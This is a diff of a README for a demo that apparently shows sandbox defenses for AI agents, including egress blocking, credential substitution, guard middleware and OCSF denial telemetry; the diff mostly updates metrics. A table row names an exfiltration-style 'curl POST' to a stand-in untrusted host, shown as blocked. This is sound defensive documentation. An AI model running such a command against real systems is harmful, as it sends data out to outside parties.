@@ -44,8 +44,8 @@ If your only defense is a system prompt telling the agent "please ignore untrust
 ## Demo
 
 - **90-Second Demo Video (`77s`, `1600×900` H.264, `5.1 MB`, metadata-stripped, 100% synthetic/sandbox data):** [`./demo/proofforge-demo.mp4`](./demo/proofforge-demo.mp4) *(cover art: [`./demo/proofforge-cover.png`](./demo/proofforge-cover.png))*
-- **Verified Live Metrics (`make verify` → `13/13 PASS`, `make test` → `21/21 PASS`):**
-  - `181` untouched OpenShell OCSF v1.8.0 records strictly from this run's live containers (`gateway` + `supervisor` streams, `18` real denials including prohibited-destination network blocks, `5/5` slots, `0` parse errors)
+- **Verified Live Metrics (`make verify` → `13/13 PASS`, `make test` → `24/24 PASS`):**
+  - `180` untouched OpenShell OCSF v1.8.0 records strictly from this run's live containers (`gateway` + `supervisor` streams, `16` real denials including prohibited-destination network blocks, `5/5` slots, `0` parse errors; filmed demo run recorded `181` events / `18` denials)
   - Distinct Rev 1 `DENY` and Rev 2 `ALLOW` `proofforge-guard` `request_id` values independently correlated (`1` + `1`, `distinct=True`) to OpenShell OCSF `metadata.correlation_uid`
   - `4/4` independent authority domains verified live (`0` console errors, `0` page errors, `0` failed requests)
 - **Workshop Console Highlights:**
@@ -75,7 +75,7 @@ ProofForge exercises the full defense-in-depth stack of **NVIDIA OpenShell** in 
 | **L7 Proxy Egress Control** | `curl POST https://untrusted-vendor.example/drop` → blocked at supervisor L7 proxy; `POST /v1/publish/1` → `HTTP 403 policy_denied`. |
 | **Provider Credential Substitution** | `$PROOFFORGE_SHIPPER_TOKEN` inside the sandbox is `openshell:resolve:env:...`; real `X-ProofForge-Token` is injected outside the sandbox only on approved requests. |
 | **Custom `PRE_CREDENTIALS` Supervisor Middleware** | `middleware/proofforge_guard.py` implements `openshell.middleware.v1.SupervisorMiddleware` + `HttpHooks` (fail-closed) and returns `HTTP 403 middleware_denied:unverified_artifact_digest` for defective Rev 1 *before* credentials are substituted. |
-| **OCSF v1.8.0 Telemetry** | Captures `181` untouched gateway (`gateway-ocsf.jsonl`) and live-owned supervisor (`OCSF-JSON`) records (`18` real denials, `prohibited_net_denial=True`, `5/5` slots, `0` parse errors) with distinct Rev 1 `DENY` and Rev 2 `ALLOW` middleware `request_id`s independently correlated to OCSF `metadata.correlation_uid`. |
+| **OCSF v1.8.0 Telemetry** | Captures `180` untouched gateway (`gateway-ocsf.jsonl`) and live-owned supervisor (`OCSF-JSON`) records (`16` real denials, `prohibited_net_denial=True`, `5/5` slots, `0` parse errors) with distinct Rev 1 `DENY` and Rev 2 `ALLOW` middleware `request_id`s independently correlated to OCSF `metadata.correlation_uid`. |
 
 ---
 
@@ -98,7 +98,7 @@ Everything runs locally on a Linux host or isolated Linux VM with Docker + Landl
 
 ```bash
 make doctor   # Verify Python, Docker Engine >= 28, OpenShell, gateway, prover, OpenClaw, gRPC & Landlock
-make test     # Run automated tests (15 stdlib tests anywhere; 21/21 with middleware/requirements.txt)
+make test     # Run automated tests (18 stdlib tests anywhere; 24/24 with middleware/requirements.txt)
 make demo     # Boot dedicated gateway, registry, middleware, prover, OpenClaw + OpenShell run & 3D console
 make verify   # Independently re-measure STLs & verify prover, OCSF correlation, middleware, probes & registry
 make down     # Cleanly tear down only recorded ProofForge sandboxes/PIDs & restore prior active gateway
